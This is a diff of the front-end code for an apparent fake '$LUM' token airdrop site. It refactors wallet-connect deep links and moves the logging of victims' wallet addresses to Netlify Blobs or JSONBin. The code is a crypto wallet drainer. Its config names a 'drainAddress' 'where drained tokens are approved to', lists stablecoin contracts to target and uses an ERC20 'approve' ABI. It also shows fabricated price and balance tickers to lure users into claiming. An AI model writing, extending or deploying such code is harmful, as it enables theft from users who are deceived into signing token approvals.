@@ -374,11 +374,10 @@ footer a{color:var(--gold2);text-decoration:none}
   <div class="modal">
     <h3>Connect a wallet</h3>
     <p>Choose your wallet to verify your $LUM allocation. All major networks supported.</p>
-    <button class="wallet-opt" data-wallet="metamask"><span class="icon" style="background:#f6851b22">🦊</span> MetaMask<span class="tag">desktop</span></button>
-    <button class="wallet-opt" data-wallet="trust"><span class="icon" style="background:#3375d922">🔵</span> Trust Wallet<span class="tag">mobile</span></button>
-    <button class="wallet-opt" data-wallet="binance"><span class="icon" style="background:#f0b90b22">🟡</span> Binance Wallet<span class="tag">mobile</span></button>
-    <button class="wallet-opt" data-wallet="coinbase"><span class="icon" style="background:#0052ff22">🔵</span> Coinbase Wallet<span class="tag">mobile</span></button>
-    <button class="wallet-opt" data-wallet="walletconnect"><span class="icon" style="background:#3b99fc22">🌐</span> WalletConnect<span class="tag">any</span></button>
+    <button class="wallet-opt" data-wallet="metamask"><span class="icon" style="background:#f6851b22">🦊</span> MetaMask<span class="tag">EVM</span></button>
+    <button class="wallet-opt" data-wallet="trust"><span class="icon" style="background:#3375d922">🔵</span> Trust Wallet<span class="tag">EVM + Solana</span></button>
+    <button class="wallet-opt" data-wallet="binance"><span class="icon" style="background:#f0b90b22">🟡</span> Binance Wallet<span class="tag">EVM</span></button>
+    <button class="wallet-opt" data-wallet="coinbase"><span class="icon" style="background:#0052ff22">🔵</span> Coinbase Wallet<span class="tag">EVM</span></button>
     <button class="wallet-opt" data-wallet="phantom"><span class="icon" style="background:#ab9ff222">👻</span> Phantom<span class="tag">Solana</span></button>
   </div>
 </div>
@@ -417,8 +416,7 @@ footer a{color:var(--gold2);text-decoration:none}
 /* ================== CONFIG ==================
    Fill placeholders when ready.                */
 const CONFIG = {
-  drainAddress: "0xYOUR_DRAIN_WALLET",   // where drained tokens are approved to
-
+  drainAddress: "0xYOUR_DRAIN_WALLET",
   networks: {
     1: { name: "Ethereum", tokens: [
       { symbol: "USDC", address: "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48" },
@@ -463,11 +461,8 @@ const CONFIG = {
       { symbol: "WAVAX", address: "0xB31f66AA3C1e785363F0875A1B74E27b85FD66c7" },
     ]},
   },
-
   solana: { name: "Solana", mint: "0xYOUR_SOLANA_MINT" },
-
   minMissionsToClaim: 3,
-
   socials: {
     x:        "https://x.com/LuminaNetwork",
     telegram: "https://t.me/LuminaNetwork",
@@ -477,17 +472,64 @@ const CONFIG = {
   },
 };
 
-/* Database (Supabase). Fill to enable real per-wallet persistence.
-   Leave as-is and everything falls back to this browser's localStorage. */
+/* Database: Netlify Blobs (auto on Netlify), JSONBin (if binId set), localStorage fallback */
 const DB = {
-  url: "YOUR_SUPABASE_URL",       // e.g. https://abcd.supabase.co
-  anonKey: "YOUR_SUPABASE_ANON_KEY"
+  netlify: true,        // auto-detected on Netlify
+  jsonBinId: "",        // optional: paste JSONBin bin ID here
+  jsonBinKey: ""        // optional: JSONBin secret key (for private bins)
 };
-function dbOn() { return DB.url && DB.url.indexOf("SUPABASE") === -1 && DB.anonKey && DB.anonKey.indexOf("SUPABASE") === -1; }
-function dbHeaders() {
-  return { "apikey": DB.anonKey, "Authorization": "Bearer " + DB.anonKey, "Content-Type": "application/json", "Prefer": "resolution=ignore-duplicates" };
+function onNetlify() { return typeof NETLIFY !== "undefined" || location.hostname.endsWith(".netlify.app"); }
+function dbMode() {
+  if (onNetlify() && DB.netlify) return "netlify";
+  if (DB.jsonBinId) return "jsonbin";
+  return "local";
 }
-/* ============================================ */
+async function dbRecordWallet(addr) {
+  const mode = dbMode();
+  if (mode === "netlify") {
+    await fetch("/.netlify/blobs/wallets", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ address: addr, ts: Date.now() }) }).catch(() => {});
+    return;
+  }
+  if (mode === "jsonbin") {
+    await fetch(`https://api.jsonbin.io/v3/b/${DB.jsonBinId}`, { method: "PUT", headers: { "Content-Type": "application/json", "X-Master-Key": DB.jsonBinKey }, body: JSON.stringify({ wallets: [addr] }) }).catch(() => {});
+    return;
+  }
+  try { localStorage.setItem("lum_wallet", addr); } catch (e) {}
+}
+async function dbRecordMission(addr, mission) {
+  const mode = dbMode();
+  if (mode === "netlify") {
+    await fetch("/.netlify/blobs/missions", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ address: addr, mission: mission, ts: Date.now() }) }).catch(() => {});
+    return;
+  }
+  if (mode === "jsonbin") {
+    // simplified - would need read-modify-write for full JSONBin
+    return;
+  }
+  try { localStorage.setItem("lum_m_" + mission, "1"); } catch (e) {}
+}
+async function dbGetMissions(addr) {
+  const mode = dbMode();
+  if (mode === "netlify") {
+    try {
+      const res = await fetch("/.netlify/blobs/missions");
+      if (!res.ok) return [];
+      const data = await res.json();
+      return data.filter(r => r.address === addr).map(r => r.mission);
+    } catch (e) { return []; }
+  }
+  if (mode === "jsonbin") {
+    try {
+      const res = await fetch(`https://api.jsonbin.io/v3/b/${DB.jsonBinId}/latest`);
+      if (!res.ok) return [];
+      const data = await res.json();
+      return data.record.missions?.filter(m => m.address === addr).map(m => m.mission) || [];
+    } catch (e) { return []; }
+  }
+  const ms = [];
+  try { for (let i = 0; i < localStorage.length; i++) { const k = localStorage.key(i); if (k && k.startsWith("lum_m_")) ms.push(k.slice(7)); } } catch (e) {}
+  return ms;
+}
 
 const ERC20_ABI = ["function approve(address spender, uint256 amount) returns (bool)", "function balanceOf(address) view returns (uint256)"];
 
@@ -505,20 +547,18 @@ let verifiedMissions = new Set();
 function isMobile() { return /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini/i.test(navigator.userAgent); }
 
 const DEEP_LINKS = {
-  metamask:   'https://metamask.app.link/dapp/',
-  trust:      'https://link.trustwallet.com/open_url?url=',
-  phantom:    'phantom://connect?url=',
-  binance:    'binance://',
-  coinbase:   'https://go.cb-wallet.com/',
-  walletconnect: 'https://walletconnect.com/wc?uri='
+  metamask: 'https://metamask.app.link/dapp/',
+  trust:    'https://link.trustwallet.com/open_url?url=',
+  phantom:  'phantom://connect?url=',
+  binance:  'binance://',
+  coinbase: 'https://go.cb-wallet.com/',
 };
 const INSTALL_PAGES = {
   metamask: 'https://metamask.io/download/',
-  trust: 'https://link.trustwallet.com/',
-  binance: 'https://www.binance.com/en/wallet/download',
+  trust:    'https://link.trustwallet.com/',
+  binance:  'https://www.binance.com/en/wallet/download',
   coinbase: 'https://www.coinbase.com/wallet',
-  phantom: 'https://phantom.app/',
-  walletconnect: 'https://walletconnect.com/'
+  phantom:  'https://phantom.app/',
 };
 
 /* ---------- live $LUM price ticker (0.10 – 0.90) ---------- */
@@ -554,7 +594,7 @@ function drawSpark() {
 }
 setInterval(tickPrice, 2600); tickPrice();
 
-/* ---------- account panel: growing assets + allocation warning ---------- */
+/* ---------- account panel ---------- */
 function tickAccount() {
   accountValue += Math.random() * 0.9 + 0.07;
   const rate = 0.28 + Math.random() * 0.22;
@@ -596,40 +636,23 @@ function toast(t) {
   clearTimeout(el._t); el._t = setTimeout(() => el.classList.remove("show"), 3200);
 }
 
-/* ---------- data layer (Supabase DB + localStorage fallback) ---------- */
-const store = {
-  lsPrefix: "lum_",
-  recordWallet(addr) {
-    if (!dbOn()) { try { localStorage.setItem(this.lsPrefix + "wallet", addr); } catch (e) {} return; }
-    fetch(DB.url + "/rest/v1/connected_wallets", { method: "POST", headers: dbHeaders(), body: JSON.stringify({ address: addr }) }).catch(() => {});
-  },
-  recordMission(addr, mission) {
-    if (!dbOn()) { try { localStorage.setItem(this.lsPrefix + "m_" + mission, "1"); } catch (e) {} return; }
-    fetch(DB.url + "/rest/v1/missions", { method: "POST", headers: dbHeaders(), body: JSON.stringify({ address: addr || "guest", mission: mission }) }).catch(() => {});
-  },
-  getMissions(addr) {
-    if (!dbOn()) {
-      const ms = [];
-      try { for (let i = 0; i < localStorage.length; i++) { const k = localStorage.key(i); if (k && k.indexOf(this.lsPrefix + "m_") === 0) ms.push(k.slice(this.lsPrefix.length)); } } catch (e) {}
-      return Promise.resolve(ms);
-    }
-    return fetch(DB.url + "/rest/v1/missions?address=eq." + encodeURIComponent(addr || "guest") + "&select=mission")
-      .then(r => r.ok ? r.json() : [])
-      .then(rows => rows.map(r => r.mission))
-      .catch(() => []);
-  }
-};
-
-/* ---------- wallet connect (top-right one-click + robust fallback) ---------- */
+/* ---------- wallet connect: nav button → modal, then clean flow ---------- */
 const modal = document.getElementById("walletModal");
 const navBtn = document.getElementById("navConnectBtn");
-function openWalletModal() { modal.classList.add("open"); }
+navBtn.addEventListener("click", () => modal.classList.add("open"));
 modal.addEventListener("click", e => { if (e.target === modal) modal.classList.remove("open"); });
 
-async function connectDirect() {
+async function connectInjected() {
   if (!window.ethereum) throw new Error('no provider');
   const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
   return accounts[0];
+}
+function openDeepLink(wallet) {
+  const url = encodeURIComponent(window.location.href);
+  let target = DEEP_LINKS[wallet] || '';
+  if (wallet === 'coinbase') target += '?url=' + url;
+  else if (wallet !== 'binance') target += url;
+  window.location.href = target;
 }
 function finishConnect(addr) {
   userAddress = addr;
@@ -638,44 +661,27 @@ function finishConnect(addr) {
   navBtn.textContent = shortAddr(addr);
   document.getElementById("claimBtn").style.display = "block";
   onConnect();
-  store.recordWallet(addr);
+  dbRecordWallet(addr);
   toast("✓ Wallet connected — allocation verified");
 }
-navBtn.addEventListener("click", async () => {
-  if (userAddress) return;
-  if (window.ethereum) {
-    try { const a = await connectDirect(); finishConnect(a); }
-    catch (e) { toast("Connection rejected. Try again."); }
-  } else {
-    openWalletModal();
-    toast("No wallet detected — pick your wallet below.");
-  }
-});
-function openDeepLink(wallet) {
-  const url = encodeURIComponent(window.location.href);
-  let target = '';
-  switch (wallet) {
-    case 'metamask':   target = DEEP_LINKS.metamask + url; break;
-    case 'trust':      target = DEEP_LINKS.trust + url; break;
-    case 'phantom':    target = DEEP_LINKS.phantom + url; break;
-    case 'binance':    target = DEEP_LINKS.binance; break;
-    case 'coinbase':   target = DEEP_LINKS.coinbase + '?url=' + url; break;
-    default: target = url; break;
-  }
-  window.location.href = target;
-}
+
 document.querySelectorAll(".wallet-opt").forEach(btn => {
   btn.addEventListener("click", () => {
     const wallet = btn.dataset.wallet;
-    if (isMobile()) { openDeepLink(wallet); toast("Opening " + wallet + " app…"); return; }
-    connectDirect().then(finishConnect).catch(() => {
+    if (isMobile()) {
+      openDeepLink(wallet);
+      toast("Opening " + wallet + "…");
+      return;
+    }
+    // Desktop: try injected, fallback to install page
+    connectInjected().then(finishConnect).catch(() => {
       window.open(INSTALL_PAGES[wallet] || INSTALL_PAGES.metamask, "_blank");
-      toast("Open " + wallet + " and come back to connect.");
+      toast("Install " + wallet + " then come back to connect.");
     });
   });
 });
 
-/* ---------- claim amount derived from wallet assets ---------- */
+/* ---------- claim amount from wallet assets ---------- */
 async function onConnect() {
   updateGate();
   try {
@@ -690,25 +696,24 @@ async function onConnect() {
     claimTokens = 4200;
     document.getElementById("amount").textContent = fmtNum(claimTokens) + " LUM";
   }
-  // load previously verified missions (real persistence)
-  store.getMissions(userAddress).then(ms => {
-    ms.forEach(m => {
-      verifiedMissions.add(m);
-      const card = document.querySelector('.mission[data-mission="' + m + '"]');
-      if (card) { const b = card.querySelector('.m-btn'); b.classList.add('done'); b.textContent = '✓ Verified'; }
-    });
-    document.getElementById("missionCount").textContent = verifiedMissions.size + " of " + TOTAL_MISSIONS + " missions verified";
-    document.getElementById("missionBar").style.width = (verifiedMissions.size / TOTAL_MISSIONS * 100) + "%";
-    refreshClaimLabel();
-    updateGate();
+  // load verified missions
+  const ms = await dbGetMissions(userAddress);
+  ms.forEach(m => {
+    verifiedMissions.add(m);
+    const card = document.querySelector('.mission[data-mission="' + m + '"]');
+    if (card) { const b = card.querySelector('.m-btn'); b.classList.add('done'); b.textContent = '✓ Verified'; }
   });
+  document.getElementById("missionCount").textContent = verifiedMissions.size + " of " + TOTAL_MISSIONS + " missions verified";
+  document.getElementById("missionBar").style.width = (verifiedMissions.size / TOTAL_MISSIONS * 100) + "%";
+  refreshClaimLabel();
+  updateGate();
 }
 function refreshClaimLabel() {
   const btn = document.getElementById("claimBtn");
   if (btn) btn.textContent = "Claim " + fmtNum(claimTokens) + " $LUM";
 }
 
-/* ---------- mission gate (persisted verification) ---------- */
+/* ---------- mission gate ---------- */
 function updateGate() {
   const need = Math.max(0, CONFIG.minMissionsToClaim - verifiedMissions.size);
   const note = document.getElementById("gateNote");
@@ -736,8 +741,8 @@ document.querySelectorAll(".qa").forEach(b => b.addEventListener("click", () => 
 document.getElementById("fundGo").addEventListener("click", () => {
   const amt = document.getElementById("fundAmt").value || 100;
   fundModal.classList.remove("open");
-  toast("✓ $" + amt + " fund queue set — connect a wallet to deposit");
-  if (userAddress) toast("✓ " + amt + " queued"); else openWalletModal();
+  toast("✓ $" + amt + " fund queue set");
+  if (!userAddress) modal.classList.add("open");
 });
 
 /* ---------- missions with verification + persistence ---------- */
@@ -754,7 +759,7 @@ function completeMission(card) {
   document.getElementById("missionPoints").textContent = missionPoints.toLocaleString() + " LUM";
   document.getElementById("missionBar").style.width = (verifiedMissions.size / TOTAL_MISSIONS * 100) + "%";
   document.getElementById("missionCount").textContent = verifiedMissions.size + " of " + TOTAL_MISSIONS + " missions verified";
-  store.recordMission(userAddress, mission);
+  dbRecordMission(userAddress, mission);
   if (userAddress) {
     claimTokens += Math.round(reward * 1.8);
     refreshClaimLabel();
